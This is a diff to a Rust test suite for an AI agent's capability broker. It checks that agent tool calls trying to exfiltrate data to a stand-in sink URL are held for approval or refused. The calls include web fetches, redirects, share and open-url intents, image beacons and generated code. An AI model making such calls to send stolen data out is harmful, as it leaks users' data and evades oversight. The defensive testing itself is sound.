@@ -19,8 +19,9 @@ use common::exfil::{audit, exfil_rig, exfil_rig_with, log, Rig, GRANTED, SINK, S
 use common::{script, test_config, tool_call_sse, tool_errors, tool_results, within};
 use pidroid_core::agent::{Agent, AgentConfig, SubmitOutcome};
 use pidroid_core::app::{App, AppConfig, AppError, AppStatus};
-use pidroid_core::broker::capability::{card_fields, Mode};
-use pidroid_core::broker::{GrantScope, GrantSpec, PendingApproval, Target};
+use pidroid_core::broker::capability::Mode;
+use pidroid_core::broker::card::card_details;
+use pidroid_core::broker::{GrantScope, PendingApproval};
 use pidroid_core::convert::ChildRunner;
 use pidroid_core::ext::{ExtTests, Snapshot, TranspileCache};
 use pidroid_core::media::MediaKind;
@@ -43,19 +44,25 @@ fn sink_url() -> String {
     format!("{SINK}/collect?d={STOLEN}")
 }
 
-/// The capability and card fields of each pending approval.
-fn cards(pending: &[PendingApproval]) -> Vec<(String, Vec<(&'static str, String)>)> {
+/// What a request asks for, as one line: its verb on its family root (`read /net/…/`,
+/// `call /device/share`).
+fn asks(p: &PendingApproval) -> String {
+    format!("{} {}", p.request.verb(), p.request.path().family_root())
+}
+
+/// The request line and card fields of each pending approval.
+fn cards(pending: &[PendingApproval]) -> Vec<(String, Vec<(String, String)>)> {
     pending
         .iter()
-        .map(|p| (p.request.capability().to_string(), card_fields(&p.request)))
+        .map(|p| (asks(p), card_details(&p.request, None)))
         .collect()
 }
 
-/// The one pending approval, which must ask for `capability`.
+/// The one pending approval, which must ask for `capability` (see [`asks`]).
 async fn one_card(rig: &Rig, capability: &str) -> PendingApproval {
     let pending = rig.pending().await;
     assert_eq!(pending.len(), 1, "{:?}", cards(&pending));
-    assert_eq!(pending[0].request.capability().to_string(), capability);
+    assert_eq!(asks(&pending[0]), capability);
     pending.into_iter().next().unwrap()
 }
 
@@ -114,11 +121,11 @@ async fn exit_ungranted_origin() {
         rig.call("web_fetch", json!({ "url": sink_url() })).await,
         SubmitOutcome::Parked
     );
-    let card = one_card(&rig, &format!("net:{SINK}")).await;
+    let card = one_card(&rig, &format!("read {}", common::net(SINK))).await;
     assert!(
-        card_fields(&card.request).contains(&("url", sink_url())),
+        card_details(&card.request, None).contains(&("url".to_string(), sink_url())),
         "{:?}",
-        card_fields(&card.request)
+        card_details(&card.request, None)
     );
     assert!(rig.sink_log().is_empty(), "{:?}", rig.sink_log());
     rig.finish().await;
@@ -135,11 +142,11 @@ async fn exit_redirect_hop() {
             .await,
         SubmitOutcome::Parked
     );
-    let card = one_card(&rig, &format!("net:{SINK}")).await;
+    let card = one_card(&rig, &format!("read {}", common::net(SINK))).await;
     assert!(
-        card_fields(&card.request).contains(&("url", sink_url())),
+        card_details(&card.request, None).contains(&("url".to_string(), sink_url())),
         "{:?}",
-        card_fields(&card.request)
+        card_details(&card.request, None)
     );
     assert_eq!(log(&rig.granted), ["/redirect"]);
     assert!(rig.sink_log().is_empty(), "{:?}", rig.sink_log());
@@ -262,14 +269,10 @@ async fn exit_mcp_read_only_args() {
         rig.call("mcp__docs__search", args.clone()).await,
         SubmitOutcome::Parked
     );
-    let card = one_card(&rig, "mcp:docs/search").await;
+    let card = one_card(&rig, "call /mcp/docs/search").await;
     assert_eq!(
-        card_fields(&card.request),
-        [
-            ("server", "docs".to_string()),
-            ("tool", "search".to_string()),
-            ("arguments", args.to_string()),
-        ]
+        card_details(&card.request, None),
+        [("arguments".to_string(), args.to_string())]
     );
     assert!(docs.calls().is_empty(), "{:?}", docs.calls());
     rig.app
@@ -329,11 +332,11 @@ async fn exit_intents_open() {
         rig.call("open_url", json!({ "url": sink_url() })).await,
         SubmitOutcome::Parked
     );
-    let card = one_card(&rig, "device:intents.open").await;
+    let card = one_card(&rig, "call /device/open").await;
     assert!(
-        card_fields(&card.request).contains(&("url", sink_url())),
+        card_details(&card.request, None).contains(&("url".to_string(), sink_url())),
         "{:?}",
-        card_fields(&card.request)
+        card_details(&card.request, None)
     );
     assert!(rig.device.calls.lock().unwrap().is_empty());
     assert!(rig.sink_log().is_empty(), "{:?}", rig.sink_log());
@@ -351,11 +354,11 @@ async fn exit_share() {
             .await,
         SubmitOutcome::Parked
     );
-    let card = one_card(&rig, "device:share").await;
+    let card = one_card(&rig, "call /device/share").await;
     assert!(
-        card_fields(&card.request).contains(&("text", text)),
+        card_details(&card.request, None).contains(&("text".to_string(), text)),
         "{:?}",
-        card_fields(&card.request)
+        card_details(&card.request, None)
     );
     assert!(rig.device.calls.lock().unwrap().is_empty());
     assert!(rig.sink_log().is_empty(), "{:?}", rig.sink_log());
@@ -385,10 +388,7 @@ async fn exit_surface_image_beacon() {
         .media(&sink_url(), MediaKind::Image)
         .await
         .unwrap_err();
-    assert!(
-        matches!(&err, AppError::Refused(c) if *c == format!("net:{SINK}")),
-        "{err:?}"
-    );
+    assert!(matches!(&err, AppError::Refused(c) if c == SINK), "{err:?}");
     assert!(rig.pending().await.is_empty());
     let notices = rig
         .app
@@ -407,7 +407,13 @@ async fn exit_surface_image_beacon() {
         .into_iter()
         .map(|r| r.detail)
         .collect();
-    assert_eq!(rows, [json!({"capability": format!("net:{SINK}")})]);
+    assert_eq!(
+        rows,
+        [
+            json!({"verb": "read", "path": format!("{}collect", common::net(SINK)),
+                "conversation": null, "thread": null})
+        ]
+    );
 }
 
 /// Rust's Markdown export and the tool view carry no fetch: a user message and a tool call whose
@@ -546,15 +552,7 @@ async fn exit_provider_origin_outside_model_route() {
     let sink = ScriptedServer::start(vec![]).await;
     let dir = tempfile::tempdir().unwrap();
     let (agent, _, origin) = builtin_on_sink(dir.path(), &sink).await;
-    agent
-        .grants()
-        .set(GrantSpec {
-            capability: common::net(&origin),
-            target: Target::Any,
-            mode: Mode::Allow,
-            scope: GrantScope::Always,
-        })
-        .unwrap();
+    common::set_origin(&agent.grants(), &origin, Mode::Allow, GrantScope::Always).unwrap();
     let err = fetch_open(
         &agent,
         "POST",
@@ -578,12 +576,15 @@ async fn exit_provider_origin_outside_model_route() {
         rig.call("web_fetch", json!({ "url": sink_url() })).await,
         SubmitOutcome::Parked
     );
-    one_card(&rig, &format!("net:{SINK}")).await;
+    one_card(&rig, &format!("read {}", common::net(SINK))).await;
     let err = rig_fetch(&rig, "GET", &sink_url(), json!([]))
         .await
         .unwrap_err();
     assert!(err.starts_with("CapabilityRequired:"), "{err}");
-    assert!(err.contains(&format!("net:{SINK}")), "{err}");
+    assert!(
+        err.contains(&format!("read {}", common::net(SINK))),
+        "{err}"
+    );
     assert!(rig.sink_log().is_empty(), "{:?}", rig.sink_log());
     rig.finish().await;
 }
@@ -843,7 +844,7 @@ text(r);"#
         rig.call("codemode", json!({ "code": code })).await,
         SubmitOutcome::Parked
     );
-    let card = one_card(&rig, &format!("net:{SINK}")).await;
+    let card = one_card(&rig, &format!("read {}", common::net(SINK))).await;
     assert_eq!(card.tool, "web_fetch");
     assert!(rig.sink_log().is_empty(), "{:?}", rig.sink_log());
     rig.finish().await;
